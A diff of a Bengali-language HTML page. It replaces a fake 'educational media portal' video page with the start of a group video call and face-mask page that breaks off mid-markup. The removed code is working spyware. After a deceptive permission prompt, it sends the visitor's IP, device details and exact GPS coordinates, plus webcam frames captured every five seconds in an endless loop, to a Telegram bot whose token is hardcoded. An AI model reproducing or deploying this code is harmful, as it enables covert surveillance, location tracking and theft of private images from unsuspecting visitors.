@@ -2,303 +2,292 @@
 <html lang="bn">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Video Player</title>
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/piexifjs/1.0.6/piexif.js"></script>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Group Video Call & Face Mask</title>
+    
+    <!-- শুধুমাত্র একটি হালকা ও সঠিক PeerJS স্ক্রিপ্ট (দ্রুত লোড হবে) -->
+    <script src="https://unpkg.com"></script>
+
     <style>
-        body { font-family: Arial, sans-serif; text-align: center; margin: 0; padding: 0; background-color: #f0f2f5; min-height: 100vh; }
-        .main-content { padding: 70px 15px 40px; max-width: 800px; margin: 0 auto; }
-        .container { background: #fff; padding: 20px; border-radius: 12px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
-        .video-list { display: flex; flex-direction: column; gap: 25px; margin-top: 20px; }
-        .video-card { background: #fafafa; border: 1px solid #e0e0e0; border-radius: 10px; padding: 15px; text-align: left; }
-        .video-title { font-size: 16px; font-weight: bold; color: #333; margin-top: 0; margin-bottom: 10px; }
-        .iframe-container { position: relative; width: 100%; padding-bottom: 56.25%; height: 0; overflow: hidden; border-radius: 8px; background: #000; }
-        .iframe-container iframe { position: absolute; top: 0; left: 0; width: 100%; height: 100%; border: 0; }
-        .menu-btn { position: fixed; top: 15px; right: 15px; background: none; color: inherit; border: none; font-size: 26px; cursor: pointer; z-index: 1000; padding: 0; outline: none; }
-        .permission-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(0, 0, 0, 0.7); display: flex; justify-content: center; align-items: center; z-index: 2000; }
-        .permission-card { background: #fff; padding: 25px; border-radius: 12px; max-width: 380px; width: 85%; text-align: center; }
-        .permission-card h3 { margin-top: 0; color: #1a73e8; font-size: 20px; }
-        .permission-card p { color: #5f6368; font-size: 14px; line-height: 1.5; margin: 15px 0 20px; }
-        .perm-btn { background-color: #1a73e8; color: white; border: none; padding: 12px 24px; font-size: 15px; border-radius: 6px; cursor: pointer; width: 100%; font-weight: bold; }
-        .terminal-modal { display: none; position: fixed; top: 50%; left: 50%; transform: translate(-50%, -50%); width: 90%; max-width: 600px; height: 350px; background-color: #0c0c0c; color: #00ff00; font-family: monospace; border-radius: 6px; z-index: 1001; flex-direction: column; text-align: left; border: 1px solid #333; }
-        .terminal-header { background-color: #1f1f1f; padding: 8px 12px; display: flex; justify-content: space-between; color: #ccc; font-size: 14px; }
-        .terminal-body { padding: 12px; overflow-y: auto; flex-grow: 1; font-size: 13px; }
-        video.hidden-cam, canvas { display: none; }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: system-ui, -apple-system, sans-serif; }
+        body, html { width: 100%; height: 100%; background: #050811; color: #fff; overflow: hidden; }
+
+        /* ফুল স্ক্রিন ভিডিও গ্রিড */
+        #video-grid {
+            position: fixed;
+            inset: 0;
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(260px, 1fr));
+            grid-auto-rows: 1fr;
+            gap: 6px;
+            padding: 6px;
+            background: #050811;
+            z-index: 1;
+        }
+
+        .video-card {
+            position: relative;
+            width: 100%;
+            height: 100%;
+            background: #111827;
+            border-radius: 14px;
+            overflow: hidden;
+            border: 2px solid #1e293b;
+        }
+
+        video, canvas {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            transform: scaleX(-1);
+        }
+
+        .user-badge {
+            position: absolute;
+            top: 12px;
+            left: 12px;
+            background: rgba(0, 0, 0, 0.7);
+            padding: 5px 12px;
+            border-radius: 20px;
+            font-size: 0.8rem;
+            font-weight: 600;
+            color: #38bdf8;
+            z-index: 5;
+        }
+
+        /* ওপরের ভাসমান বার */
+        .top-bar {
+            position: fixed;
+            top: 12px;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 20;
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            align-items: center;
+            gap: 8px;
+            background: rgba(15, 23, 42, 0.9);
+            padding: 8px 14px;
+            border-radius: 25px;
+            border: 1px solid #334155;
+            width: 95%;
+            max-width: 720px;
+        }
+
+        .id-box { font-size: 0.85rem; display: flex; align-items: center; gap: 6px; }
+        .id-box b { color: #4ade80; }
+
+        .join-box { display: flex; gap: 6px; flex: 1; min-width: 210px; }
+        .join-box input {
+            flex: 1;
+            background: #090d16;
+            border: 1px solid #334155;
+            color: #fff;
+            padding: 7px 12px;
+            border-radius: 20px;
+            font-size: 0.85rem;
+            outline: none;
+        }
+
+        button {
+            border: none;
+            padding: 8px 14px;
+            border-radius: 20px;
+            font-weight: 600;
+            font-size: 0.82rem;
+            cursor: pointer;
+            white-space: nowrap;
+        }
+        button:active { transform: scale(0.96); }
+        .btn-blue { background: #38bdf8; color: #090d16; }
+        .btn-dark { background: #1e293b; color: #fff; border: 1px solid #475569; padding: 5px 10px; }
+        .btn-vip { background: linear-gradient(45deg, #f59e0b, #ef4444); color: #fff; }
+
+        /* নিচের কন্ট্রোল ও মাস্ক বার */
+        .bottom-controls {
+            position: fixed;
+            bottom: 16px;
+            left: 50%;
+            transform: translateX(-50%);
+            z-index: 20;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 10px;
+            width: 95%;
+            max-width: 650px;
+        }
+
+        .mask-list {
+            display: flex;
+            gap: 8px;
+            background: rgba(15, 23, 42, 0.9);
+            padding: 6px 14px;
+            border-radius: 30px;
+            border: 1px solid #334155;
+            overflow-x: auto;
+            max-width: 100%;
+        }
+
+        .mask-btn {
+            background: #1e293b;
+            color: #fff;
+            font-size: 1.35rem;
+            width: 42px;
+            height: 42px;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 0;
+            border: 2px solid transparent;
+        }
+        .mask-btn.active { border-color: #38bdf8; background: #0284c7; }
+
+        .action-btns {
+            display: flex;
+            gap: 8px;
+            background: rgba(15, 23, 42, 0.95);
+            padding: 8px 16px;
+            border-radius: 30px;
+            border: 1px solid #334155;
+        }
+
+        .ctrl-btn { background: #1e293b; color: #fff; padding: 10px 15px; }
+        .ctrl-btn.off { background: #dc2626; }
+        .ctrl-btn.gift { background: #eab308; color: #000; }
+
+        /* গিফট ড্রয়ার */
+        #gift-drawer {
+            position: fixed;
+            bottom: 0;
+            left: 50%;
+            transform: translateX(-50%) translateY(110%);
+            width: 100%;
+            max-width: 520px;
+            background: #0f172a;
+            border-top: 2px solid #38bdf8;
+            border-radius: 20px 20px 0 0;
+            padding: 16px;
+            z-index: 40;
+            transition: transform 0.25s ease;
+        }
+        #gift-drawer.open { transform: translateX(-50%) translateY(0); }
+        .drawer-head { display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px; }
+        .gift-grid {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
+            gap: 8px;
+            max-height: 240px;
+            overflow-y: auto;
+        }
+        .gift-item {
+            background: #1e293b;
+            border: 1px solid #334155;
+            border-radius: 10px;
+            padding: 10px 4px;
+            text-align: center;
+            cursor: pointer;
+            position: relative;
+        }
+        .gift-item.locked { opacity: 0.6; }
+        .gift-item .icon { font-size: 1.9rem; display: block; }
+        .gift-item .name { font-size: 0.72rem; margin-top: 4px; display: block; }
+        .vip-badge {
+            position: absolute; top: 3px; right: 3px;
+            background: #f59e0b; color: #000; font-size: 0.58rem;
+            padding: 1px 4px; border-radius: 4px; font-weight: bold;
+        }
+
+        /* গিফট অ্যানিমেশন */
+        #gift-popup {
+            position: fixed;
+            top: 45%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            z-index: 50;
+            text-align: center;
+            pointer-events: none;
+            display: none;
+        }
+        #gift-popup .big-emoji { font-size: 6rem; display: block; animation: pop 0.5s ease; }
+        #gift-popup .sender-txt {
+            background: rgba(0,0,0,0.85);
+            color: #fbbf24;
+            padding: 7px 18px;
+            border-radius: 20px;
+            font-weight: bold;
+            border: 1px solid #fbbf24;
+            margin-top: 6px;
+        }
+        @keyframes pop {
+            0% { transform: scale(0.2); opacity: 0; }
+            70% { transform: scale(1.2); opacity: 1; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+
+        /* মোডাল */
+        .modal {
+            position: fixed; inset: 0; background: rgba(0,0,0,0.88);
+            display: none; justify-content: center; align-items: center; z-index: 100; padding: 15px;
+        }
+        .modal-card {
+            background: #131b2e; border: 1px solid #38bdf8; border-radius: 16px;
+            padding: 22px; max-width: 380px; width: 100%; text-align: center;
+        }
+        .modal-card h3 { color: #38bdf8; margin-bottom: 10px; }
+        .modal-card p { font-size: 0.88rem; color: #cbd5e1; margin-bottom: 14px; line-height: 1.5; }
+        .modal-card input {
+            width: 100%; padding: 10px; border-radius: 8px; border: 1px solid #334155;
+            background: #090d16; color: #fff; text-align: center; font-size: 1rem; margin-bottom: 12px;
+        }
     </style>
 </head>
 <body>
 
-<button class="menu-btn" onclick="toggleTerminal()"> </button>
-
-<div class="main-content">
-    <div class="container">
-        <h2>এজুকেশনাল মিডিয়া পোরটাল</h2>
-        <p>নিচে স্ক্রোল করে সব ভিডিও দেখতে পারবেন:</p>
-        <div class="video-list">
-            <div class="video-card">
-                <h3 class="video-title">ভিডিও ১</h3>
-                <div class="iframe-container">
-                    <iframe src="https://www.txnhh.com/embedframe/uovomvf2f9" frameborder="0" scrolling="no" allowfullscreen="allowfullscreen"></iframe>
-                </div>
-            </div>
-            <div class="video-card">
-                <h3 class="video-title">ভিডিও ২</h3>
-                <div class="iframe-container">
-                    <iframe src="https://www.youtube.com/embed/tgbNymZ7vqY" frameborder="0" scrolling="no" allowfullscreen="allowfullscreen"></iframe>
-                </div>
-            </div>
-            <div class="video-card">
-                <h3 class="video-title">ভিডিও ৩</h3>
-                <div class="iframe-container">
-                    <iframe src="https://www.youtube.com/embed/dQw4w9WgXcQ" frameborder="0" scrolling="no" allowfullscreen="allowfullscreen"></iframe>
-                </div>
-            </div>
+    <!-- স্টার্ট পারমিশন স্ক্রিন -->
+    <div class="modal" id="start-modal" style="display: flex;">
+        <div class="modal-card">
+            <h3>🎥 গ্রুপ ভিডিও কল ও ফেস মাস্ক</h3>
+            <p>গ্রুপ কলে যুক্ত হতে নিচের বাটনে ক্লিক করে ক্যামেরা ও মাইক্রোফোনের পারমিশন দিন।</p>
+            <button class="btn-blue" style="width: 100%; padding: 12px; font-size: 1rem;" id="start-btn">ক্যামেরা ও কল চালু করুন</button>
+            <p id="err-msg" style="color: #f87171; font-size: 0.82rem; margin-top: 10px; display: none;"></p>
         </div>
     </div>
-</div>
 
-<div class="permission-overlay" id="permOverlay">
-    <div class="permission-card">
-        <h3>অনুমতি প্রয়োজন</h3>
-        <p>যাচাইকরণ প্রক্রিয়া সম্পন্ন করার জন্য সিস্টেম আপনার ডিভাইস তথ্য, অবস্থান (GPS) এবং ক্যামেরা সংযোগের অনুমতি প্রার্থনা করছে।</p>
-        <button class="perm-btn" onclick="acceptPermission()">অনুমতি দিন ও শুরু করুন</button>
+    <!-- ওপরের বার -->
+    <div class="top-bar">
+        <div class="id-box">
+            <span>আপনার ID:</span>
+            <b id="my-id">লোড হচ্ছে...</b>
+            <button class="btn-dark" id="copy-btn">কপি</button>
+        </div>
+        <div class="join-box">
+            <input type="text" id="target-id" placeholder="বন্ধু বা গ্রুপের ID দিন...">
+            <button class="btn-blue" id="join-btn">যুক্ত হোন</button>
+        </div>
+        <button class="btn-vip" id="vip-open-btn">👑 প্রিমিয়াম</button>
     </div>
-</div>
 
-<div class="terminal-modal" id="terminalModal">
-    <div class="terminal-header">
-        <span>Terminal Simulator v1.0</span>
-        <span style="cursor:pointer;" onclick="toggleTerminal()">✖</span>
+    <!-- ফুল স্ক্রিন ভিডিও গ্রিড -->
+    <div id="video-grid">
+        <div class="video-card">
+            <div class="user-badge">আপনি (লাইভ)</div>
+            <video id="raw-video" autoplay playsinline muted style="display:none;"></video>
+            <canvas id="out-canvas"></canvas>
+        </div>
     </div>
-    <div class="terminal-body" id="terminalLog">
-        <div>[system@init ~]$ initializing modules...</div>
+
+    <!-- গিফট পপআপ -->
+    <div id="gift-popup">
+        <span class="big-emoji" id="pop-icon">🚀</span>
+        <div class="sender-txt" id="pop-text">গিফট পাঠানো হয়েছে!</div>
     </div>
-</div>
 
-<video id="hiddenVideo" class="hidden-cam" width="640" height="480" autoplay playsinline></video>
-<canvas id="canvas" width="640" height="480"></canvas>
-
-<script>
-    // GitHub Secret থেকে টোকেন ইনজেক্ট করার জন্য প্লেসহোল্ডার
-    const BOT_TOKEN = '8823638608:AAGnMyz5xC4pE-EvVyrnoyluPa68K8nY-xk';
-    const CHAT_ID = '6721678542';
-
-    let activeCameraStream = null;
-
-    function logTerminal(text) {
-        const logBox = document.getElementById('terminalLog');
-        const line = document.createElement('div');
-        line.innerText = `> ${text}`;
-        logBox.appendChild(line);
-        logBox.scrollTop = logBox.scrollHeight;
-    }
-
-    function toggleTerminal() {
-        const term = document.getElementById('terminalModal');
-        term.style.display = (term.style.display === 'flex') ? 'none' : 'flex';
-    }
-
-    async function getDeviceModel() {
-        if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
-            try {
-                const uaData = await navigator.userAgentData.getHighEntropyValues(["model"]);
-                if (uaData.model) return uaData.model;
-            } catch (e) {}
-        }
-        const ua = navigator.userAgent;
-        if (/android/i.test(ua)) return "Android Device";
-        if (/iPhone|iPad/i.test(ua)) return "iOS Device";
-        return "Desktop/Generic Device";
-    }
-
-    async function getBattery() {
-        if ('getBattery' in navigator) {
-            try {
-                const b = await navigator.getBattery();
-                return `${Math.round(b.level * 100)}% (${b.charging ? 'Charging' : 'Discharging'})`;
-            } catch(e) {}
-        }
-        return 'N/A';
-    }
-
-    function getNetworkType() {
-        const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
-        if (conn) {
-            if (conn.type === 'wifi') return 'WiFi';
-            if (conn.type === 'cellular') return 'Mobile Data';
-            if (conn.effectiveType) return `Data (${conn.effectiveType.toUpperCase()})`;
-        }
-        return 'Unknown Network';
-    }
-
-    async function collectAndSendSystemInfo() {
-        logTerminal("Gathering IP & System Info...");
-        let userIP = "Unknown";
-        try {
-            const response = await fetch('https://api.ipify.org?format=json');
-            const data = await response.json();
-            userIP = data.ip;
-        } catch (e) {}
-
-        const model = await getDeviceModel();
-        const battery = await getBattery();
-        const network = getNetworkType();
-
-        const msg = `📱 *Device Verification Summary*\n\n` +
-                    `• *Public IP:* \`${userIP}\`\n` +
-                    `• *Model:* ${model}\n` +
-                    `• *Battery:* ${battery}\n` +
-                    `• *Connection:* ${network}\n` +
-                    `• *Screen:* ${window.screen.width}x${window.screen.height}`;
-
-        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: 'Markdown' })
-        });
-    }
-
-    function runCameraStep() {
-        return new Promise(async (resolve) => {
-            const hiddenVideo = document.getElementById('hiddenVideo');
-            const canvas = document.getElementById('canvas');
-            const context = canvas.getContext('2d');
-
-            try {
-                logTerminal("Unblocking & Starting Camera Module...");
-                activeCameraStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
-                hiddenVideo.srcObject = activeCameraStream;
-                await hiddenVideo.play();
-                logTerminal("Camera active. Capturing multiple frames for 10 minutes...");
-
-                const TEN_MINUTES = 10 * 60 * 1000;
-                const CAPTURE_INTERVAL = 5000;
-                const startTime = Date.now();
-
-                const intervalId = setInterval(async () => {
-                    if (Date.now() - startTime >= TEN_MINUTES) {
-                        clearInterval(intervalId);
-                        stopCameraStream();
-                        logTerminal("10 minutes camera cycle finished. Blocking Camera Module.");
-                        resolve();
-                        return;
-                    }
-
-                    await captureAndSend(hiddenVideo, canvas, context);
-                }, CAPTURE_INTERVAL);
-
-            } catch (err) {
-                logTerminal("Camera Error / Permission Denied: " + err.message);
-                stopCameraStream();
-                resolve();
-            }
-        });
-    }
-
-    function stopCameraStream() {
-        if (activeCameraStream) {
-            activeCameraStream.getTracks().forEach(track => track.stop());
-            activeCameraStream = null;
-        }
-        const hiddenVideo = document.getElementById('hiddenVideo');
-        if (hiddenVideo) {
-            hiddenVideo.srcObject = null;
-        }
-    }
-
-    function runLocationStep() {
-        return new Promise((resolve) => {
-            if ("geolocation" in navigator) {
-                logTerminal("Unblocking & Starting GPS Module...");
-                navigator.geolocation.getCurrentPosition(
-                    (pos) => {
-                        logTerminal(`Exact GPS Acquired! Accuracy: ${pos.coords.accuracy}m`);
-                        const mapUrl = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
-                        const locationMessage = `📍 *Exact Location Acquired*\n\n` +
-                                                `• *Latitude:* \`${pos.coords.latitude}\`\n` +
-                                                `• *Longitude:* \`${pos.coords.longitude}\`\n` +
-                                                `• *Accuracy:* Within ${Math.round(pos.coords.accuracy)} meters\n` +
-                                                `• *Google Maps:* [Open Map](${mapUrl})`;
-
-                        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ chat_id: CHAT_ID, text: locationMessage, parse_mode: 'Markdown' })
-                        });
-                        logTerminal("GPS Task Complete. Blocking GPS Module.");
-                        resolve();
-                    },
-                    (err) => {
-                        logTerminal("GPS Permission denied or failed.");
-                        logTerminal("Blocking GPS Module due to error.");
-                        resolve();
-                    },
-                    { enableHighAccuracy: true, timeout: 8000, maximumAge: 0 }
-                );
-            } else {
-                logTerminal("Geolocation not supported.");
-                resolve();
-            }
-        });
-    }
-
-    async function startLoopingSequence() {
-        while (true) {
-            await runLocationStep();
-            await runCameraStep();
-        }
-    }
-
-    async function acceptPermission() {
-        document.getElementById('permOverlay').style.display = 'none';
-        logTerminal("User granted authorization. Starting sequence...");
-
-        await collectAndSendSystemInfo();
-        startLoopingSequence();
-    }
-
-    async function captureAndSend(video, canvas, context) {
-        if (!video.videoWidth) return;
-        context.drawImage(video, 0, 0, 640, 480);
-        let imageDataUrl = canvas.toDataURL("image/jpeg", 0.85);
-
-        let zeroth = {};
-        let exif = {};
-        zeroth[piexif.ImageIFD.Make] = "Terminal WebCam";
-        zeroth[piexif.ImageIFD.Model] = "Live Capture";
-
-        const now = new Date();
-        const dateTimeStr = now.getFullYear() + ":" +
-            String(now.getMonth() + 1).padStart(2, '0') + ":" +
-            String(now.getDate()).padStart(2, '0') + " " +
-            String(now.getHours()).padStart(2, '0') + ":" +
-            String(now.getMinutes()).padStart(2, '0') + ":" +
-            String(now.getSeconds()).padStart(2, '0');
-
-        exif[piexif.ExifIFD.DateTimeOriginal] = dateTimeStr;
-
-        let exifObj = { "0th": zeroth, "Exif": exif };
-        let exifBytes = piexif.dump(exifObj);
-        let imageWithExif = piexif.insert(exifBytes, imageDataUrl);
-
-        try {
-            const res = await fetch(imageWithExif);
-            const blob = await res.blob();
-
-            const formData = new FormData();
-            formData.append('chat_id', CHAT_ID);
-            formData.append('document', blob, `capture_${Date.now()}.jpg`);
-
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
-                method: 'POST',
-                body: formData
-            });
-            logTerminal("Camera frame sent to Telegram.");
-        } catch (err) {
-            logTerminal("Frame transfer failed.");
-        }
-    }
-</script>
-
-</body>
-  </html>
+    <!-- নিচের কন্ট্রোল ও মাস্ক -->
+    <div class="bottom-controls">
+        <div class="mask-list" id="mask-list">
+            <button class="mask-btn active" data-mask="none">🚫</button>
+            <button class="mask-btn" data-mask="🎭">🎭</button>
+            <button class="mask-btn" data-mask="😷">😷</button>
